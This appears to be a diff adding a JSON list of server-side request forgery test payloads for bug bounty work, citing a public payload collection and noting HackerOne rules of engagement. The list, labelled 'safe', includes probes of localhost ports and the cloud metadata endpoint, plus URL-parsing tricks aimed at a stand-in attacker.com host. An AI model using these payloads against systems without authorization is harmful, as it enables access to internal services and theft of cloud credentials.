@@ -1,0 +1,17 @@
+{
+  "type": "ssrf",
+  "updated": "2026-11-02T00:57:59.488447",
+  "verified_source": "https://raw.githubusercontent.com/swisskyrepo/PayloadsAllTheThings/master/Server%20Side%20Request%20Forgery/README.md",
+  "safe_payloads": [
+    "http://127.0.0.1:80",
+    "http://127.0.0.1:22",
+    "http://169.254.169.254/latest/meta-data/",
+    "http://169.254.169.254/latest/meta-data/hostname",
+    "http://0.0.0.0/",
+    "http://[::]/",
+    "https://example.com",
+    "http://127.0.0.1:80@attacker.com",
+    "http://0.0.0.0%09@attacker.com"
+  ],
+  "note": "Safe PoC only: alert(document.domain), @@version, hostname, example.com, 2 test accounts, RoE X-HackerOne-Research radicalglitch IP REDACTED rate limit 1 req/sec Reference ID handling"
+}
